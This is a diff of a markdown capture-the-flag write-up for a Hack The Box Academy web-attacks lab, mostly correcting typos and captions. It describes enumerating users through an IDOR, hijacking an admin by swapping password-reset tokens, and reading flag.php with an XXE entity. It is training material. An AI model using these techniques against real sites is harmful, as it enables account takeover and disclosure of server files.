+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/web-attacks/p036_02.jpg)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/web-attacks/p036_03.jpg)
-*_Figure 36.3 — Lab execution and output verification (Page 36)_*
+*Figure 36.3 — Lab execution and output verification (Page 36)*
 
 
-Lets keep it in the repeater for now and move back to the proxy. If we move
+Let's keep it in the repeater for now and move back to the proxy. If we move
 forward on the proxy – it will take us to the dashboard – '/profile.php':
 
 The details obtained in '/api.php/user/74' are presented in the main dashboard
 page.
 
-Back to the repeater, lets try to change the '74' in the URL path to lets say.. '75':
+Back to the repeater, let's try to change the '74' in the URL path to let's say.. '75':
 
 We got the details of another user 'h.ray'.
 
-Lets automate the process with a bash script that extracts and prints the details
+Let's automate the process with a bash script that extracts and prints the details
 for all of the usernames for all the 'uid's. (after some trial and error – the range
 is 1 to 100):
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/web-attacks/p037_01.jpg)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/web-attacks/p037_02.jpg)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 
 ```bash
@@ -941,22 +953,25 @@ We will put the script in a file called 'mass_check4.sh' (as seen in the
 screenshot above) give it execution permissions and run:
 ```bash
 chmod u+x mass_check4.sh
-```
 ./masscheck4.sh
+```
 
 ![Figure 38.1 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/web-attacks/p038_01.jpg)
-*_Figure 38.1 — Lab execution and output verification (Page 38)_*
+*Figure 38.1 — Lab execution and output verification (Page 38)*
 
 
 *
 *
 
 
-That's a lot of details. Lets try to look for any admin in it:
+That's a lot of details. Let's try to look for any admin in it:
+
+```bash
 ./masscheck4.sh | grep -i admin
+```
 
 
-We've found an administrator! 'a.corrales' with the uid of 52. lets try to take
+We've found an administrator! 'a.corrales' with the uid of 52. let's try to take
 over his user .
 
 Now, simply change the '/api.php/user/74' to '/api.php/user/52' and proceed
@@ -965,64 +980,64 @@ Instead – we will go in our usual htb-student account to settings (interceptor
 off):
 
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/web-attacks/p039_01.jpg)
-*_Figure 39.1 — Lab execution and output verification (Page 39)_*
+*Figure 39.1 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.2 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/web-attacks/p039_02.jpg)
-*_Figure 39.2 — Lab execution and output verification (Page 39)_*
+*Figure 39.2 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.3 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/web-attacks/p039_03.jpg)
-*_Figure 39.3 — Lab execution and output verification (Page 39)_*
+*Figure 39.3 — Lab execution and output verification (Page 39)*
 
 
 We have the options to change the password.
 Before we do that – we set the interceptor off again, and change to some
-arbitrary password, lets say 'jonsnow' – and Submit:
+arbitrary password, let's say 'jonsnow' – and Submit:
 
-We see the first request is to '/api.php/token/74' . Lets get that to a repeater as
+We see the first request is to '/api.php/token/74' . Let's get that to a repeater as
 well, and see what we get in the response:
 
 ![Figure 40.1 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/web-attacks/p040_01.jpg)
-*_Figure 40.1 — Lab execution and output verification (Page 40)_*
+*Figure 40.1 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/web-attacks/p040_02.jpg)
-*_Figure 40.2 — Lab execution and output verification (Page 40)_*
+*Figure 40.2 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.3 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/web-attacks/p040_03.jpg)
-*_Figure 40.3 — Lab execution and output verification (Page 40)_*
+*Figure 40.3 — Lab execution and output verification (Page 40)*
 
 
 We got the token of user 74 – meaning 'htb-student' token.
-Lets change '74' to '52' – 'a.corrales' user:
+Let's change '74' to '52' – 'a.corrales' user:
 
-We got a different token – that's 'a.corrales' token. Lets keep that for now and
+We got a different token – that's 'a.corrales' token. Let's keep that for now and
 proceed with the proxy, hitting 'forward':
 
 We got to another request – directed to '/reset.php' . in it – a POST request with
-the parameeters 'uid' – which is our 'htb-student' uid, 'htb-student' token. And
+the parameters 'uid' – which is our 'htb-student' uid, 'htb-student' token. And
 the new password.
 
-Lets change the 'uid' to 52, the token to 'a.corrales' we obtained from the
+Let's change the 'uid' to 52, the token to 'a.corrales' we obtained from the
 repeater, and change the method to GET (remember – right click the request
 →  Change request method):
 
 ![Figure 41.1 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/web-attacks/p041_01.jpg)
-*_Figure 41.1 — Lab execution and output verification (Page 41)_*
+*Figure 41.1 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/web-attacks/p041_02.png)
-*_Figure 41.2 — Lab execution and output verification (Page 41)_*
+*Figure 41.2 — Lab execution and output verification (Page 41)*
 
 
-When all is ready, lets enter 'Forward':
+When all is ready, let's enter 'Forward':
 
 'Password changed successfully'.
-Lets set the interceptor off, logout and login to 'a.corrales' with the new
+Let's set the interceptor off, logout and login to 'a.corrales' with the new
 password: 'a.corrales:jonsnow'
 
 ![Figure 42.1 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/web-attacks/p042_01.jpg)
-*_Figure 42.1 — Lab execution and output verification (Page 42)_*
+*Figure 42.1 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.2 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/web-attacks/p042_02.png)
-*_Figure 42.2 — Lab execution and output verification (Page 42)_*
+*Figure 42.2 — Lab execution and output verification (Page 42)*
 
 
 *note – for this screenshot I disabled the password field hide characters via
@@ -1030,32 +1045,32 @@ web developer tools, for clarity. *
 
 And we are in. we can immediately observe that a.corrales as administrator has
 the option to add event.
-Lets set the interceptor on and click on 'ADD EVENT', we will send the
+Let's set the interceptor on and click on 'ADD EVENT', we will send the
 intercepted request to the repeater, and observe the response:
 
 ![Figure 43.1 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/web-attacks/p043_01.png)
-*_Figure 43.1 — Lab execution and output verification (Page 43)_*
+*Figure 43.1 — Lab execution and output verification (Page 43)*
 
 ![Figure 43.2 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/web-attacks/p043_02.png)
-*_Figure 43.2 — Lab execution and output verification (Page 43)_*
+*Figure 43.2 — Lab execution and output verification (Page 43)*
 
 
 We can see in the response line 19 – that the event addition uses xml function.
-Lets go back to the proxy and hit 'Forward':
+Let's go back to the proxy and hit 'Forward':
 
-Keeping the interceptor on, lets fill some details and Submit:
+Keeping the interceptor on, let's fill some details and Submit:
 
 ![Figure 44.1 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/web-attacks/p044_01.png)
-*_Figure 44.1 — Lab execution and output verification (Page 44)_*
+*Figure 44.1 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.2 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/web-attacks/p044_02.jpg)
-*_Figure 44.2 — Lab execution and output verification (Page 44)_*
+*Figure 44.2 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.3 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/web-attacks/p044_03.jpg)
-*_Figure 44.3 — Lab execution and output verification (Page 44)_*
+*Figure 44.3 — Lab execution and output verification (Page 44)*
 
 
-We can see the details of the event in the request body. Lets send that to the
+We can see the details of the event in the request body. Let's send that to the
 repeater:
 
 We can see the name tag 'winterfell victory parade' is being displayed in the
@@ -1072,17 +1087,17 @@ And in 'name' tag – we will place:
 &company;
 
 ![Figure 45.1 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/web-attacks/p045_01.jpg)
-*_Figure 45.1 — Lab execution and output verification (Page 45)_*
+*Figure 45.1 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.2 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/web-attacks/p045_02.jpg)
-*_Figure 45.2 — Lab execution and output verification (Page 45)_*
+*Figure 45.2 — Lab execution and output verification (Page 45)*
 
 
 The marked output on the response window – that's the base64 encoded
-flag.php – lets decode it:
+flag.php – let's decode it:
 
 ![Figure 46.1 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/web-attacks/p046_01.png)
-*_Figure 46.1 — Lab execution and output verification (Page 46)_*
+*Figure 46.1 — Lab execution and output verification (Page 46)*
 
 
 ---
